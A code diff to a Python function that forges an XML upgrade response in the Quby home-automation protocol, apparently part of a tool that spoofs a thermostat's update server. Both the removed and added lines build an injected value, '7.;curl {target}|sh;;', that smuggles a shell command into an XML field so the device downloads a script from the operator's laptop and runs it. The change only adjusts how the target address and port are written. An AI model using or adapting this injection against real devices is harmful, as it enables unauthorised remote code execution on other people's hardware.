@@ -142,7 +142,9 @@ def make_upgrade_response(
     dest_cn = _xml_attr(cn or "unknown")
     uuid = _xml_attr(dest_uuid or (f"{cn}:hcb_config" if cn else "unknown:hcb_config"))
     rid = _xml_attr(requestid or "1")
-    inject = _xml_attr(f"7.;curl {laptop_ip}:{int(payload_port)}|sh;;")
+    port_int = int(payload_port)
+    target = laptop_ip if port_int == 80 else f"{laptop_ip}:{port_int}"
+    inject = _xml_attr(f"7.;curl {target}|sh;;")
     return (
         f'<action xmlns:u="http://schema.homeautomationeurope.com/quby" class="response" '
         f'uuid="0429a450-bd0c-11e0-962b-0800200c9a66" destuuid="{uuid}" '
